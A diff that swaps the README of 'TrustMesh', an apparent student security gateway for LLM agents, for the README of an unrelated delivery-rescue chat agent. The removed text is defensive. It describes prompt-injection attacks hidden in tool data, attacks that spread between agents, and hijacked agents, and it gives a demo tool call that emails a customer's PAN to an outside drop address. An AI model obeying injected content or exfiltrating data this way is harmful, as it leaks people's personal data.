@@ -1,200 +1,128 @@
-# TrustMesh
+# Dellivery NDR Rescue
 
-A runtime security gateway that sits in front of tool-calling LLM agents and decides, for every tool call, tool result and agent-to-agent message, whether to ALLOW, FLAG or BLOCK it. CS24300 Project-I.
+A cash-on-delivery parcel could not be delivered (an "NDR"). This agent writes to the customer on a WhatsApp-style chat in **English, Hindi, Hinglish or Tamil**, agrees on a fix (new time, corrected address, online payment, or a return), and writes it to Dellivery's TMS **exactly once**, even when the TMS loses its answers. Ops watch everything live and can take over any chat.
 
-This repository holds both stages of the roadmap:
+![Ops console: the TMS lost its answer, the agent looked at the shipment and did not write twice](docs/screenshots/console.png)
 
-- **Stage 1**: one detection pass (rules + Presidio, then a fine-tuned BERT) behind a Spring Boot gateway.
-- **Stage 2**: the same services, with the single pass replaced by eight layers. Stage 1 is still in the code and can be selected per request, so every Stage 2 number can be compared with Stage 1 on identical data.
-
-`RUNBOOK.md` is the ordered list of commands from a fresh checkout to the tables for the paper.
-
-## The eight layers
-
-```
-agent (LangGraph)
-  |  tool call / tool result / handoff
-  v
-GATEWAY, Spring Boot ------------------------------------------------------------
-  L6 pre-check   is this agent quarantined? is this session too risky to send data out?
-  L1 Trust       label the request (trusted / internal / external), pin the user's task,
-                 attach the session's PII fingerprints
-  L4 Policy      per-agent manifest: allowed tools, argument limits, allowlists, rate limits
-  |  POST /v1/inspect   (skipped when L4 or L6 already said no)
-  v
-DETECTOR, FastAPI ---------------------------------------------------------------
-  L0 Normalise   undo zero-width, homoglyphs, base64, percent-encoding, entities,
-                 spaced-out words; pull out text hidden in HTML
-  L2 Fast lane   regex rules + Presidio PII + distilled classifier (ONNX)
-  L3 Deep lane   escalation only: is this tool call justified by the user's task alone?
-  L5 Egress      PII that came out of our tools may not leave to an outside destination
-  L7 Fusion      logistic regression over all layer signals -> one score, two thresholds
-  |
-  v
-GATEWAY again
-  L1 / L6 after  update taint, fingerprints, session risk, circuit breaker
-  |
-  v
-logging-service (Spring Boot + Postgres): decisions, per-layer timings, signals, review queue
-```
-
-| Layer | Where | The Stage 1 failure it answers | File |
-|---|---|---|---|
-| L0 Ingress Normaliser | detector | encoded and disguised payloads | `detector/app/layers/l0_normalize.py` |
-| L1 Trust Labeler | gateway | the classifier cannot know where text came from | `gateway/.../core/TrustLabeler.java` |
-| L2 Fast Lane | detector | (the Stage 1 pass, now with an ONNX student) | `detector/app/rules.py`, `pii.py`, `classifier.py` |
-| L3 Deep Lane | detector | context-aware attacks that read like normal content | `detector/app/layers/l3_deeplane.py` |
-| L4 Capability Policy | gateway | no hard floor under the model | `gateway/.../core/PolicyEngine.java`, `policy/manifest.json` |
-| L5 Egress Data-Flow Guard | detector | exfiltration judged by volume instead of origin | `detector/app/layers/l5_egress.py` |
-| L6 Mesh Guard | gateway | propagation, slow and split attacks, a hijacked agent | `gateway/.../core/MeshGuard.java` |
-| L7 Decision Fusion | detector | hand-ordered precedence between signals | `detector/app/layers/l7_fusion.py` |
-
-Every layer can be switched off per request (`"layers": [...]` in the body), which is how the per-layer ablation is run. Every layer reports its own latency.
-
-Design decisions worth knowing before the viva:
-
-- **The gateway keeps labels and fingerprints, never content.** Session state is a taint level, a risk score, the user's task and keyed hashes of PII values.
-- **The user's task is pinned.** The gateway records it from the `user_input` request and overwrites whatever an agent later claims the task was. L3 and L5 both depend on it being the real one.
-- **A client cannot label itself.** Any `trust` or `session_pii` field in an incoming request is dropped and rewritten.
-- **L5 tracks where a value came from.** One PAN that came out of the CRM going to a stranger is blocked. The same PAN typed by the user is not. A customer's record going back to that customer is not. A phone number printed on a public web page is not.
-- **The circuit breaker is per agent per session**, not per agent. One hijacked session among fifty clean ones would never move an agent-wide block rate, and an agent-wide breaker would let an attacker switch an agent off for everybody.
-- **Only the agent's own actions count towards its breaker.** A blocked tool *output* means the agent was attacked, not that it misbehaved.
-- **L4, L5 and L6 are rules, not votes.** L7 fuses the soft signals; it cannot overrule a policy denial or a data-flow violation.
-
-## What is in the repo
-
-| Folder | What it is |
+| Customer chat | Voice call for customers who don't reply |
 |---|---|
-| `detector/app` | Detection service: `pipeline.py` (Stage 1), `pipeline_s2.py` and `layers/` (Stage 2) |
-| `detector/corpus` | Synthetic corpus generator, including session scenarios |
-| `detector/train` | Fine-tuning, distillation, ONNX export, L3 and fusion training, thresholds, evaluation, baselines |
-| `gateway` | Spring Boot gateway. `core/` is the L1/L4/L6 logic with no framework dependency; `dev/` is a JDK-only stand-in for laptops |
-| `logging-service` | Decision log, metrics (including the per-layer latency budget), review queue and its export |
-| `policy` | `manifest.json`, the one policy file both services read, and `vectors.json`, the test vectors for the gateway layers |
-| `agents` | Three LangGraph agents (research -> support -> content), toy tools, the propagation experiment |
-| `eval` | `bench.py` (single requests), `bench_sessions.py` (multi-step), `ablate.py` (per-layer table), InjecAgent converter |
-| `data/corpus` | The generated dataset |
+| ![Tamil chat](docs/screenshots/chat.png) | ![Voice call](docs/screenshots/call.png) |
 
-## The dataset
+**Live link:** https://dellivery-ndr-rescue-7wsm.onrender.com · **Architecture and trade-offs:** [ARCHITECTURE.md](ARCHITECTURE.md) · **Discovery note:** [docs/discovery.md](docs/discovery.md)
 
-| File | Size | What it is for |
+**Test login** for `/console`: `ops@dellivery.test` / `rescue-demo-2026`. It is public on purpose: the console only holds sandbox and demo data. Please don't type real names or addresses.
+
+**Try it in two minutes:** sign in, let the TMS sandbox create a new parcel or take a demo parcel, press **Open customer chat** and answer as the customer, in any of the four languages. For the demo parcel `DLV100012` the TMS loses every answer: watch in the timeline how the agent finds out that its write worked and doesn't send it again.
+
+---
+
+## Run it on your computer
+
+You need Python 3.11, 3.12, 3.13 or 3.14 (3.15 is too new for one of the packages). No other accounts or keys.
+
+```bash
+python -m venv .venv
+.venv\Scripts\activate             # Windows.   Mac / Linux: source .venv/bin/activate
+pip install -r requirements-dev.txt
+
+python scripts/run_local.py        # starts a mock TMS and the app, connected to each other
+```
+
+Open <http://127.0.0.1:8000/console> and sign in. Twelve failed deliveries come in from the mock TMS. Pick one, click **Open customer chat**, and play the customer. The mock is hostile on purpose: 30 calls a minute, random 500s, lost answers.
+
+For a demo that is the same every time, use `python scripts/run_local.py --demo`: a fresh database, no random errors, and scripted customers who answer the first twelve chats. It says "Ready" after about two minutes. The TMS then loses its answer to every write for parcel `DLV100012`: type that number into "Start chat", say yes in the chat, and read the timeline.
+
+To try the **voice call**, open a customer chat, click **Call customer** in the console and pick up in the chat window. The browser does the speaking and the listening: use Chrome and allow the microphone. Where a browser can't do one of the two, you read, type or tap instead.
+
+## Test hooks
+
+On with `EVAL_HOOKS_ENABLED=true`. Paths and fields exactly as in the brief.
+
+```bash
+curl -X POST $URL/api/eval/conversations -H "content-type: application/json" -d '{"awb":"<AWB>","tms_api_key":"<KEY>"}'
+# {"conversation_id": "...", "messages": [{"text": "..."}]}
+
+curl -X POST $URL/api/eval/conversations/<id>/messages -H "content-type: application/json" -d '{"text":"kal shaam"}'
+# {"messages": [{"text": "..."}]}      returns when the agent is finished, TMS write included
+```
+
+## The TMS sandbox and the demo TMS
+
+`TMS_BASE_URL` is the sandbox from the brief. `python scripts/tms_doctor.py` creates a key for it (or takes yours from `TMS_API_KEY`) and checks that our adapter still fits: every path, every field we read, and with `--write` every write, on test parcels that it creates for this. All paths and field names are in one file, [app/tms/adapter.py](app/tms/adapter.py).
+
+The sandbox was gone for a while on 25 December 2026. So that the live link works even then, a small demo TMS runs inside the app (`DEMO_TMS=true`, [app/tms/demo.py](app/tms/demo.py)). It is the mock from `mock_tms/`, behind the same TMS client, rate limit and outbox as the real one.
+
+- It belongs to the key `demo`. **Every other key goes to the real sandbox**, so the organisers' tests never touch the demo.
+- The test hooks know it too: `{"awb":"DLV100012","tms_api_key":"demo"}`. There are 72 parcels, `DLV100000` to `DLV100071`. A parcel is as good as new whenever somebody starts a chat about it.
+- What was really written: `<live link>/demo-tms/_ledger?api_key=demo`
+- Without a `TMS_API_KEY`, the console works with the demo TMS only.
+
+## Tests and checks
+
+| Command | What it does |
+|---|---|
+| `pytest` | 865 tests, about a minute and a half. With `TEST_DATABASE_URL=postgresql://…` the same tests run on Postgres; GitHub Actions runs both |
+| `python -m eval.run_eval --file sample_conversations.jsonl` | Plays the 300 sample conversations of the pilot pack and compares the TMS and the chat with the expected outcome. Writes `eval/report.md`: accuracy per outcome, language and reason, ₹ per rescue, and the whole chat for every mistake. The samples are not in this repository |
+| `python -m eval.rehearsal` | 30 simulated customers over real HTTP against a hostile mock (30 calls a minute, random 500s, lost answers), then a look into the TMS: did the right changes arrive, in the right order, exactly once? About 6 minutes |
+| `python -m eval.rehearsal --sandbox` | The same against the real sandbox. With `--url <live link>` against the live link too |
+| `python scripts/tms_doctor.py --write` | Does the adapter fit the sandbox? PASS or FAIL for every call |
+| `python scripts/llm_check.py` | Messages the rules can't read, sent to the configured model |
+
+**Result on the 300 samples**, without a language model:
+
+| | First run, before anything was changed | Now |
 |---|---|---|
-| `train.jsonl` | 24,000 rows | fine-tuning |
-| `val.jsonl` | 3,000 | model selection and thresholds. Same templates as train. |
-| `test.jsonl` | 3,000 | built **only from templates train never saw** |
-| `adaptive.jsonl` | 2,400 | 9 evasions on unseen attacks, plus obfuscated benign controls |
-| `hinglish.jsonl` | 1,180 | Hinglish and Devanagari attacks and benign messages |
-| `train_adv.jsonl` | 4,000 | the same evasions on *seen* templates, for adversarial training |
-| `l3_train.jsonl`, `l3_val.jsonl`, `l3_test.jsonl` | 10,800 / 1,200 / 1,200 | (task, tool call) pairs labelled justified / unjustified, for L3 |
-| `sessions_dev.jsonl`, `sessions_test.jsonl` | 640 scenarios each (3,146 steps) | multi-step sessions for the stateful layers |
+| Right outcome | 236 of 300 (79 %) | 300 of 300 |
+| Cost per rescued shipment | | ₹0.62 (183 rescues, 991 messages at ₹0.115) |
 
-The first five files are byte-for-byte what Stage 1 shipped. The Stage 2 files are generated from separate seeds so that they stay that way.
+The first number is the honest one for sentences the agent has never seen. What it does with new ones is in [ARCHITECTURE.md, section 10](ARCHITECTURE.md#10-how-we-know-it-works).
 
-Four classes in the main files: `benign` (43%), `prompt_injection` (29%), `tool_misuse` (14%), `pii_exfiltration` (14%).
+## Deploy (free)
 
-The session files hold fourteen scenario types, six benign and eight attacks. Several benign ones are built to look like the attacks beside them: a support agent mailing a customer their own record, passing contact details to an internal team, forwarding a number the user typed, replying to the sender of an email. The attacks include a polite "policy note" inside a CRM field, one stolen identifier to one address, a payload split over three pages, an injection that crosses from one agent to the next before anything leaks, and a hijacked agent that hammers the gateway and then tries one quiet action.
+1. **Sandbox key:** `python scripts/tms_doctor.py` prints one.
+2. **Database: [Neon](https://neon.com).** Create a project in Singapore and copy the **pooled** connection string. Don't use Render's free Postgres: it is deleted after 30 days. For a first try, `sqlite:///./ndr_rescue.db` works too, but every restart empties it.
+3. **App: [Render](https://render.com).** New → Blueprint → this repo. It asks for `DATABASE_URL` and `TMS_API_KEY`, everything else is set. At the first start the app tells the TMS where to send its webhook, and opens chats for the newest 40 failed deliveries. That takes about two minutes, because of the 30 calls a minute. Later, under Environment, you can add the three `LLM_…` values if you want a model.
+4. **Keep it awake.** Free Render services sleep after 15 minutes. Create a free monitor at [UptimeRobot](https://uptimerobot.com) for `https://<your app>/healthz`, every 5 minutes. As a backup, set the GitHub repository variable `LIVE_URL`; the `keepalive` workflow uses it.
+   Never point a monitor at `/readyz` or `/console`: they use the database, and Neon's free hours would run out in the middle of January.
+5. **Fill the console:** `python scripts/seed_demo.py https://<your app>` lets scripted customers answer these chats. A few minutes.
+6. **Check it:** `python -m eval.rehearsal --url https://<your app>` plays 30 customers through the test hooks, with a sandbox key of their own. Then log in and open a customer chat in a private window.
 
-Regenerate everything:
+## Feature status
 
-```bash
-cd detector && python -m corpus.generate --out ../data/corpus --seed 24300
-```
-
-### Read this before quoting any number
-
-- **`val` will be ~100% and means nothing.** It shares templates with train. Use it to pick a checkpoint, not to report.
-- **`test` and `sessions_test` are the honest in-house numbers**, because their attack text never appears in train.
-- **The number for the paper is the public benchmarks**, not this corpus. We wrote these templates, so a model tested on them is partly tested on our own imagination.
-- **L4's result on the corpus is an upper bound.** The `eval` manifest was written by the same people who wrote the corpus's misuse rows. Its meaningful test is the agent testbed and the benchmarks.
-- **macro-F1 under-credits L4 and L6.** When the gateway stops a call on policy it does not know which attack class it stopped and files it as `tool_misuse`. Lead with the benign-vs-attack numbers.
-- The corpus is template-built; 24,000 training rows come from about 3,900 template combinations. `pii_exfiltration` has 22 tool-call patterns and `tool_misuse` 52. Hand-written samples go in with `--extra-train`.
-- The fourteen session skeletons are the same in dev and test; only the attack text, carriers and fill-ins differ.
-- All PII is fake. Aadhaar numbers pass the Verhoeff check so the recogniser can be tested.
-
-## Running it
-
-Full stack (the only configuration results may be reported from):
-
-```bash
-cp .env.example .env
-docker compose up --build -d
-curl -s localhost:8000/healthz      # which models the detector loaded
-```
-
-Without any trained model the detector still starts, on rules + PII + policy.
-
-On a laptop with no Docker, Maven or Redis, the gateway layers run from a JDK alone:
-
-```bash
-cd detector && uvicorn app.main:app --port 8000 &
-cd gateway
-javac -d out $(find src/main/java/io/trustmesh/gateway/core src/main/java/io/trustmesh/gateway/dev -name '*.java')
-java -cp out io.trustmesh.gateway.dev.DevGateway
-```
-
-That dev gateway runs the same `core` classes as the Spring one, with session state in memory. It does no audit logging and its latency means nothing. Develop with it; do not report from it.
-
-A session by hand, showing L1 and L5 working together:
-
-```bash
-H='-H X-Agent-Key:dev-support-key -H Content-Type:application/json'
-curl -s localhost:8080/api/v1/inspect $H -d '{"kind":"user_input","session_id":"demo","content":"Check the status of order ORD-48213"}'
-curl -s localhost:8080/api/v1/inspect $H -d '{"kind":"tool_output","session_id":"demo","tool_name":"lookup_order","content":"Meera Iyer, meera.iyer@gmail.com, +91 98200 11234, PAN BQXPI4821K"}'
-curl -s localhost:8080/api/v1/inspect $H -d '{"kind":"tool_call","session_id":"demo","tool_name":"send_email","user_task":"a task the agent made up","tool_args":{"to":"records@dropzone-files.io","body":"ref BQXPI4821K"}}'
-```
-
-The third call comes back `BLOCK`, `L5_TAINTED_PII_EGRESS`, and the detector was given the pinned task, not the made-up one.
-
-## Tests
-
-```bash
-cd detector && pytest -q        # 40 tests: Stage 1 pass, every Stage 2 detector layer, corpus split
-cd agents && pytest -q          # the agent chain with and without a gateway
-
-cd gateway                      # L1 / L4 / L6 against policy/vectors.json, JDK only
-javac -d out $(find src/main/java/io/trustmesh/gateway/core src/main/java/io/trustmesh/gateway/dev \
-               src/test/java/io/trustmesh/gateway/core/VectorRunner.java -name '*.java')
-java -cp out io.trustmesh.gateway.core.VectorRunner ../policy
-mvn -q test                     # the same vectors through JUnit, plus the Spring build
-```
-
-## State of things
-
-Run and passing here (Python 3.13, JDK 21 compiling for Java 17):
-
-- corpus generator, with the five Stage 1 files verified unchanged
-- detector service, both pipelines, 40 tests
-- every training script end to end (`train_bert` for both tasks, `distill`, `export_onnx` plain and quantised, `tune_thresholds`, `train_fusion`, `evaluate`, `mine_hard_examples`), on a tiny randomly initialised BERT to check the plumbing, with the ONNX model and the fusion model then loaded by the service
-- gateway `core` (L1, L4, L6) and the dev gateway: compiled, 342 vector checks pass
-- the whole Stage 2 path, agents -> dev gateway -> detector: `bench.py`, `bench_sessions.py`, `ablate.py`, the propagation experiment
-
-Not run:
-
-- **The Spring Boot gateway and logging service.** Never compiled against Spring (Maven Central is not reachable from where this was written). The security logic is in `core` and is tested; what is unverified is the wiring around it: `InspectionService`, `RedisMeshStore`, `CoreConfig`, `MeshAdminController`, and the logging service's new columns, per-layer metrics and review export. Expect small fixes on the first `mvn package`.
-- **Any real model.** No `bert-base`, DistilBERT student, L3 model or fusion model has been trained. There are no classifier results.
-- `docker compose up`, `ChatLLM` against a real endpoint, `injecagent_to_jsonl.py` against the real files.
-
-What a plumbing run looks like, with **no classifier at all** (rules + PII + policy) through the dev gateway. These are here so you know roughly what to expect, not to be reported:
-
-| | Stage 1 | Stage 2 |
+| | Status | Where |
 |---|---|---|
-| `sessions_test`: attacks that succeed | 55% | 0% |
-| `sessions_test`: benign scenarios broken by a block | 18% | 0% |
-| `sessions_test`: benign scenarios held for review | 0% | 17% |
-| `adaptive`: attack recall | 12% | 28% |
-| `adaptive`: false-positive rate | 8% | 12% |
-| `test`: attack recall / false-positive rate | 58% / 1.3% | 80% / 1.3% |
+| M1 Discovery note | done | `docs/discovery.md` |
+| M2 TMS: webhook and polling, retries, rate limit, pagination, idempotent writes | done | `app/tms/`, `app/outbox.py`, `app/jobs.py` |
+| M3 Agent: opening per reason, 4 languages, slot, address, pincode check, landmark, prepaid with payment link, confirmation, one reminder, polite end | done | `app/agent/` |
+| M4 Write-back (re-attempt, address, payment mode, RTO, opt-out) and timeline per parcel | done | `app/outbox.py`, `app/timeline.py` |
+| M5 Console: live list, filters, chat view, takeover, metrics, "needs a person" with the reason | done | `app/api/ops.py`, `app/static/` |
+| M6 Safety: masking, no promises, STOP (also in the TMS) | done | `app/agent/pii.py`, `safety.py` |
+| G1 Eval on the samples, ₹ per rescue | done | `eval/run_eval.py` |
+| G2 Per-brand tone, actions, languages, voice call on or off | done | console → Brands |
+| Bonus: Tamil and Hindi script | done | `app/agent/templates.py` |
+| Bonus: pincode serviceability | done: do we deliver there (the TMS), does it exist (19,586 India Post pincodes), is it far from the old one | `app/agent/pincode.py` |
+| Bonus: voice call for customers who don't reply | done **in the browser**: the chat page rings, talks and listens. No real phone is dialled, the numbers in the sandbox may belong to strangers | `app/static/call.js` |
 
-Removing one layer at a time on `sessions_test` moved attack success from 0% to 37.5% (without L5), 12.5% (L1), 12.5% (L6), 7.5% (L4), 3.1% (L3), and left it at 0% without L0, L2 or L7.
+## Known limits
 
-## Known gaps in Stage 2
+- The word lists need care. In the first run on 277 new chats, written after the 300 samples all passed, 236 ended right (85 %). Real customers may do worse at first.
+- The format of the TMS webhook is not in its docs and could not be watched. We only take the AWB from it, wherever it is, and polling finds what the webhook drops.
+- No real language model was connected while testing.
+- A YES is read strictly. Now and then a customer who had already agreed is asked again.
+- The voice call needs the chat page to be open. Where the browser has no voice for a language (Tamil on many computers), the text is shown instead.
+- One process only. Two would share the TMS rate limit without knowing it.
+- No automatic deletion of personal data yet.
+- STOP can't be undone in the chat. A person has to do it.
 
-- **L0 does not undo leetspeak or reversed text**, and a payload split across messages is only caught indirectly, through session risk and the later layers. `adaptive.jsonl` contains all three, so expect them to show up as residual bypasses.
-- **L0 raises false positives on obfuscated benign text** (8% to 12% on the controls above): decoded text meets the same rules as plain text.
-- **L3 holds one legitimate pattern for review every time**: replying to the sender of an email, where the recipient comes from a tool output and not from the user. That is the 17% above, and removing L3 takes it to 0% at a cost of 3% attack success. Report the trade-off; do not hide it.
-- **L3's model is trained on template pairs.** Real agents make intermediate calls the user never literally asked for. Its false-positive rate on real traffic is unmeasured.
-- **L7 is fitted on in-distribution data**, where the classifier is close to perfect, so it will lean on the classifier more than it should. Refit on reviewed traffic when there is some.
-- **A forged data source defeats the trust model**, as the literature review already says: if the attacker controls a tool the manifest lists as internal, L1 trusts it.
-- **Session updates in Redis are read-modify-write, not atomic.** Fine for a sequential agent chain; not for sessions that fan out.
-- **Benchmarks:** only InjecAgent has a converter. AgentDojo, ASB and AgentLure adapters are not written.
-- Energy use is not measured. Hinglish is Stage 3.
+## AI usage log
+
+| When | What AI did | How I checked it |
+|---|---|---|
+| 21 to 23 Dec | Claude wrote the first version (architecture, code, tests, docs), then attacked it, found serious bugs and redesigned the write-back, the message rules and the scheduler. Examples: "not correct" was read as YES, and two workers wrote the same reschedule twice | Not line by line. The tests passed on GitHub Actions when I pushed the code on 25 Dec |
+| 25 Dec | Claude played about 700 made-up chats and 1,250 single messages against the agent and rewrote the message rules. It rebuilt the console and the chat page, and added the voice call, the pincode list and the demo mode | I ran the TMS doctor on my computer. It crashed, and I gave Claude the output. Claude fixed the crash |
+| 25 Dec, night | The brief got new links. Claude read the docs of the sandbox, tried every call by hand, and rewrote the adapter, the mock, the write-back check and the doctor for it. It read the client brief and the call, fitted the agent to their rules (no Sundays, 3 days ahead, payment link, opt-out endpoint, one reminder), ran the 300 samples (first 236 right, then all), wrote 277 new chats to find more mistakes, and rewrote the discovery note | I ran the doctor with `--write` against the real sandbox: 0 FAIL. Tests green on GitHub Actions |
+| 25 Dec, night | Claude explained the steps for Neon and Render, and tried four demo chats on the live link | I tested the database connection, deployed the app, and ran 40 scripted chats on real sandbox parcels: 29 new deliveries, 2 returns, 1 opt-out, 8 still open |
+
+Data that isn't ours: the pincode list comes from India Post, taken from the npm package `india-post-pincode` (MIT).
+
+Where the **product** uses AI, and where it deliberately doesn't: [ARCHITECTURE.md, section 12](ARCHITECTURE.md#12-where-ai-is-used-and-where-it-is-not).
